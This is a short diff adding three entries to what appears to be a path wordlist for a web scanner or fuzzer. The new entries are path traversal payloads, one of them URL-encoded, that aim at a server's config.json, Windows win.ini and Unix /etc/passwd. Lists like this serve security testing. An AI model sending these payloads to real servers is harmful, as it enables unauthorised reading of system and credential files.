@@ -331,3 +331,6 @@
 /feed/
 /api/v1/version
 /config.dat
+/Electron/download/windows/..\..\..\Http\webroot\config.json
+/Electron/download/windows/\windows\win.ini
+/public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd
